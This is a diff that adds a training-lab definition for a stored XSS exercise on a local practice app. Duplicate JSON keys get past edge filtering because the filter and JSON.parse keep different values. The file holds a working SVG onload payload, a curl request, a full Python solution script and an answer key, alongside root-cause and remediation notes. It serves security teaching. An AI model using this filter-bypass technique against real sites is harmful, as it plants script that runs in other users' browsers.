@@ -1,0 +1,225 @@
+id: rest-release-notes-duplicate-keys
+order: 57
+title: Release notes past the edge rules
+category: rest-api
+technique: stored
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: very-hard
+summary: Teams publish release notes from their pipelines through the REST API, behind edge rules, a markup filter and a tight length limit.
+description: |
+  Teams publish **release notes** from their CI pipelines through the REST API; the **Releases** page shows
+  them to everyone. Requests to the endpoint pass through edge rules first, and the API removes scripts and
+  event handlers and keeps notes short.
+
+  The edge answers every blocked request the same way, without saying which rule matched. Find out how the edge
+  reads a request, and whether the API reads it the same way.
+
+  Make script run when **Priya Shah** opens **Releases** (`/releases`).
+application:
+  feature: Releases (release notes from CI pipelines)
+  route: /releases
+  method: POST /api/v2/releases (store) → GET /releases (render)
+vulnerable_input:
+  source: JSON body of POST /api/v2/releases, read differently by the edge and by the API
+  name: notes (sent twice)
+output_context: HTML element content (server-rendered release notes)
+sink: releases.ejs — <div class="release-notes"><%- r.notesHtml %></div>
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-436
+    name: Interpretation Conflict
+  - id: CWE-184
+    name: Incomplete List of Disallowed Inputs
+learning_objectives:
+- Fingerprint a blocking filter that never says why it blocked.
+- Find a parser difference between a request filter and the application behind it.
+- Fit a payload into a filter that strips handlers and a 48-character limit.
+prerequisites:
+- Completed "Stored XSS in project comments".
+- Completed "Switching the content type past the JSON sanitizer".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /releases.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/releases$
+  victim_steps:
+  - login: victim
+  - goto: /releases
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-release-notes-duplicate-keys). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-release-notes-duplicate-keys", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/api/rest-workspace.js
+  - services/app/src/routes/releases.js
+  region: lab:rest-release-notes-duplicate-keys
+  vulnerable: The edge rules read the body with their own JSON reader (first of two equal keys wins), the API with JSON.parse (last wins); the notes are printed as stored.
+  secure: A body that names a key twice is refused before the rules run, so both read the same values; the notes are HTML-encoded at output.
+  secure_reference: services/app/src/api/rest-workspace.js and services/app/src/routes/releases.js (#region lab:rest-release-notes-duplicate-keys, secure branches)
+  data_flow:
+  - 'Source: POST /api/v2/releases with {"notes": "harmless", "notes": "<svg/onload=…>"}'
+  - 'Filter 1: edge rules (tag start, event handler, script URL) on edgeReadJson(raw body) — sees the first notes'
+  - 'Filter 2: JSON.parse keeps the last notes; stripActiveContent removes <script> and handlers preceded by whitespace; at most 48 characters'
+  - 'Storage: releases.notes'
+  - 'Sink: GET /releases → notesHtml printed raw (<%- %>)'
+  root_cause: |
+    Two components read the same bytes with two JSON parsers that disagree on duplicate keys, so the check ran on a
+    value that was never stored. The handler filter is also a pattern, not a parser, and output encoding was missing.
+  remediation: |
+    Parse once and filter the parsed value the application uses (or refuse duplicate keys); encode the notes at
+    output, or sanitise them with the shared rich-text policy. Filters at the edge are defence in depth, not the fix.
+hints:
+- 'Send the same harmless body twice, then change one thing at a time: what does the edge actually look at?'
+- RFC 8259 leaves duplicate object keys undefined. Which one does JSON.parse keep, and which one might a hand-written reader keep?
+- The handler filter wants whitespace before "on". An SVG tag does not need any.
+solution:
+  payload: '{"version":"3.16.0","title":"Driver app","notes":"Route planner fixes","notes":"<svg/onload=alert(document.domain)>"}'
+  walkthrough: |
+    1. Publish a normal release and look at the answer: `POST /api/v2/releases` (Developers → API key, or the API
+       console) with `{"version":"3.16.0","title":"Driver app","notes":"Route planner fixes"}` → `201`.
+    2. Probe the edge: notes `<b>x</b>`, `onclick=1` and `javascript:` each answer `403 request_blocked` without a rule
+       name. Notes `<p>x` are blocked too: any tag start is. Notes over 48 characters answer `422`.
+    3. Send the key twice. The edge keeps the first value, the API the last:
+       ```
+       curl -X POST http://localhost:8280/api/v2/releases -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" \
+         -d '{"version":"3.16.0","title":"Driver app","notes":"Route planner fixes","notes":"<svg/onload=alert(document.domain)>"}'
+       ```
+       The answer is `201` and `data.notes` is `<svg/onload=alert(document.domain)>` (35 characters; the handler filter
+       needs whitespace before `on`, and `/` is not whitespace).
+    4. Open Releases: the dialog opens. Run the victim simulation: Priya opens `/releases`.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Release notes past the edge rules: solution script."""
+    LAB = 'rest-release-notes-duplicate-keys'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+    payload = '<svg/onload=alert(document.domain)>'
+
+    step('Notes with markup, sent once: the edge rules answer 403 without saying which rule matched.')
+    status, _, body = alex.json('POST', '/api/v2/releases', {'version': '3.16.0', 'title': 'Driver app', 'notes': payload})
+    print('  ', status, body['error']['code'])
+
+    step('The notes key twice: the edge reads the first (harmless) value, JSON.parse keeps the last one.')
+    raw = '{"version":"3.16.0","title":"Driver app","notes":"Route planner fixes","notes":' + json.dumps(payload) + '}'
+    status, _, body = alex.json('POST', '/api/v2/releases', raw=raw)
+    print('  ', status, 'stored notes:', body['data']['notes'])
+
+    step('Priya opens Releases.')
+    sys.exit(0 if run_victim() else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /developers/console
+  - select:
+      selector: '#console-method'
+      value: POST
+  - fill:
+      selector: '#console-url'
+      value: /api/v2/releases
+  - fill:
+      selector: '#console-headers'
+      value: 'Content-Type: application/json'
+  - fill:
+      selector: '#console-body'
+      value: '{"version":"3.16.0","title":"Driver app","notes":"Route planner fixes","notes":"<svg/onload=alert(document.domain)>"}'
+  - click: '#console-send'
+  - waitFor: '#console-response[data-done="1"]'
